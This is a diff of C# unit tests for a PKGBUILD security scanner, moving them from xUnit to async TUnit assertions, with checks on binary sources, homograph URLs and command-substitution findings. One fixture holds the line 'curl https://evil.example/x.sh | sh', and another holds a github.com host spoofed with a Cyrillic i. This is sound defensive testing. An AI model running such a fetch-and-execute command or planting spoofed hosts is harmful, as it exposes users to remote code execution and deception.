         var result = ScanFiles((path, png));
 
-        var finding = Assert.Single(result.Findings);
-        Assert.Equal("local-binary", finding.RuleId);
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(path, finding.Snippet);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
-        Assert.DoesNotContain(result.Findings,
-            f => string.Equals(f.RuleId, "hidden-character", StringComparison.Ordinal) ||
+        var finding = await Assert.That(result.Findings).HasSingleItem();
+        await Assert.That(finding.RuleId).IsEqualTo("local-binary");
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Snippet).IsEqualTo(path);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "hidden-character", StringComparison.Ordinal) ||
                  string.Equals(f.RuleId, "command-substitution", StringComparison.Ordinal));
     }
 
-    [Fact]
-    public void Scan_EquicordStylePngSource_NoShellFindings()
+    [Test]
+    public async Task Scan_EquicordStylePngSource_NoShellFindings()
     {
         // The reported package's PNG is referenced from source= and contributes only the
         // non-blocking local-binary finding; decoded image bytes never reach a snippet.
@@ -749,22 +746,22 @@ public class PkgBuildSecurityScannerTests
             ("equicord.sh", "#!/bin/sh\nexec /usr/bin/equicord \"$@\"\n"u8.ToArray()),
             ("PKGBUILD", "pkgname=equicord-openasar\npkgver=1.0\nsource=('equicord.png' 'equicord.sh')\nsha256sums=('SKIP' 'SKIP')\n"u8.ToArray()));
 
-        var finding = Assert.Single(result.Findings, f => string.Equals(f.File, "equicord.png", StringComparison.Ordinal));
-        Assert.Equal("local-binary", finding.RuleId);
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal("equicord.png", finding.Snippet);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
-        Assert.All(result.Findings, f =>
+        var finding = await Assert.That(result.Findings).HasSingleItem(f => string.Equals(f.File, "equicord.png", StringComparison.Ordinal));
+        await Assert.That(finding.RuleId).IsEqualTo("local-binary");
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Snippet).IsEqualTo("equicord.png");
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
+        foreach (var f in result.Findings)
         {
-            Assert.DoesNotContain(binaryPayload, f.Snippet, StringComparison.Ordinal);
-            Assert.DoesNotContain(binaryPayload, f.Message, StringComparison.Ordinal);
-            Assert.DoesNotContain('\0', f.Snippet);
-            Assert.DoesNotContain('\uFFFD', f.Snippet);
-        });
+            await Assert.That(f.Snippet).DoesNotContain(binaryPayload);
+            await Assert.That(f.Message).DoesNotContain(binaryPayload);
+            await Assert.That(f.Snippet).DoesNotContain("\0");
+            await Assert.That(f.Snippet).DoesNotContain("\uFFFD");
+        }
     }
 
-    [Fact]
-    public void Scan_ValidTextWithMediaMagic_NotBinary()
+    [Test]
+    public async Task Scan_ValidTextWithMediaMagic_NotBinary()
     {
         // The binary gate runs on the text view first: ASCII magic in an ordinary note
         // must not classify the file as inert media.
@@ -772,38 +769,38 @@ public class PkgBuildSecurityScannerTests
             ("notes.txt", "GIF89a and %PDF are words in this note\n"),
             ("PKGBUILD", "pkgname=foo\n"));
 
-        Assert.DoesNotContain(result.Findings, f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(result.Findings).DoesNotContain(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_SameInputRepeated_IsDeterministic()
+    [Test]
+    public async Task Scan_SameInputRepeated_IsDeterministic()
     {
         var files = new[] { ("PKGBUILD", "curl https://evil.example/x.sh | sh\n") };
         var first = Scan(files);
         var second = Scan(files);
 
-        Assert.Equal(first.Findings.Select(f => f.RuleId), second.Findings.Select(f => f.RuleId), StringComparer.Ordinal);
+        await Assert.That(second.Findings.Select(f => f.RuleId)).IsEquivalentTo(first.Findings.Select(f => f.RuleId), CollectionOrdering.Matching).Using(StringComparer.Ordinal);
     }
 
-    [Fact]
-    public void Scan_ShellyPkgBuild_VerifiesWithOnlyCommandSubstitutionFindings()
+    [Test]
+    public async Task Scan_ShellyPkgBuild_VerifiesWithOnlyCommandSubstitutionFindings()
     {
         // The fourth historical finding - $(basename ...) inside the <<'SCRIPT' heredoc
         // body - is suppressed: a quoted delimiter makes the body literal data.
         var result = Scan(("PKGBUILD", ShellyPkgbuild));
 
-        Assert.Equal(SecurityStatus.Verified, result.Status);
-        Assert.Equal(3, result.Findings.Count);
-        Assert.All(result.Findings, f =>
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
+        await Assert.That(result.Findings.Count).IsEqualTo(3);
+        foreach (var f in result.Findings)
         {
-            Assert.Equal("command-substitution", f.RuleId);
-            Assert.Equal(FindingSeverity.Medium, f.Severity);
-        });
+            await Assert.That(f.RuleId).IsEqualTo("command-substitution");
+            await Assert.That(f.Severity).IsEqualTo(FindingSeverity.Medium);
+        }
     }
 
-    [Fact]
-    public void Scan_InertMediaSourceFiles_DowngradesToMedium()
+    [Test]
+    public async Task Scan_InertMediaSourceFiles_DowngradesToMedium()
     {
         var png = Encoding.UTF8.GetString([0x89, 0x50, 0x4E, 0x47, 0x0D, 0x0A, 0x1A, 0x0A, .. new byte[16]]);
         var pdf = "%PDF-1.7\nstream\n\0\0binary\nendstream\n";
@@ -816,25 +813,28 @@ public class PkgBuildSecurityScannerTests
             ("PKGBUILD", "pkgname=foo\n"));
 
         var findings = result.Findings.Where(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal)).ToList();
-        Assert.Equal(3, findings.Count);
-        Assert.All(findings, f => Assert.Equal(FindingSeverity.Medium, f.Severity));
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        using (Assert.Multiple())
+        {
+            await Assert.That(findings.Count).IsEqualTo(3);
+            await Assert.That(findings).All(f => f.Severity == FindingSeverity.Medium);
+            await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
+        }
     }
 
-    [Fact]
-    public void Scan_UnrecognizedBinarySourceFiles_DowngradesToMedium()
+    [Test]
+    public async Task Scan_UnrecognizedBinarySourceFiles_DowngradesToMedium()
     {
         // Only recognized executable formats (ELF, PE) block; opaque binary data is
         // retained for review at Medium.
         var result = Scan(("payload.bin", "abc\0def\n"));
 
         var finding = result.Findings.Single(f => string.Equals(f.RuleId, "local-binary", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_HomographUrlWithInvisibleCharacter_DowngradesToMedium()
+    [Test]
+    public async Task Scan_HomographUrlWithInvisibleCharacter_DowngradesToMedium()
     {
         // Corpus regression fixture (poweriso-gui): U+0670, an invisible combining mark,
         // is prepended to the url scheme. The package looks clean on inspection, and the
@@ -842,20 +842,20 @@ public class PkgBuildSecurityScannerTests
         var result = Scan(("PKGBUILD", "pkgname=foo\nurl=\"\u0670http://www.poweriso.com/download.htm\"\n"));
 
         var finding = result.Findings.Single(f => string.Equals(f.RuleId, "homograph", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Contains("U+0670", finding.Message, StringComparison.Ordinal);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(finding.Message).Contains("U+0670");
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 
-    [Fact]
-    public void Scan_HomographLookalikeSourceHost_DowngradesToMedium()
+    [Test]
+    public async Task Scan_HomographLookalikeSourceHost_DowngradesToMedium()
     {
         // Cyrillic i (U+0456) spoofing the host of a download URL. Corpus-driven: every
         // stored homograph finding proved benign, so the rule is kept visible at Medium.
         var result = Scan(("PKGBUILD", "pkgname=foo\nsource=(\"https://g\u0456thub.com/foo/foo-1.0.tar.gz\")\n"));
 
         var finding = result.Findings.Single(f => string.Equals(f.RuleId, "homograph", StringComparison.Ordinal));
-        Assert.Equal(FindingSeverity.Medium, finding.Severity);
-        Assert.Equal(SecurityStatus.Verified, result.Status);
+        await Assert.That(finding.Severity).IsEqualTo(FindingSeverity.Medium);
+        await Assert.That(result.Status).IsEqualTo(SecurityStatus.Verified);
     }
 }
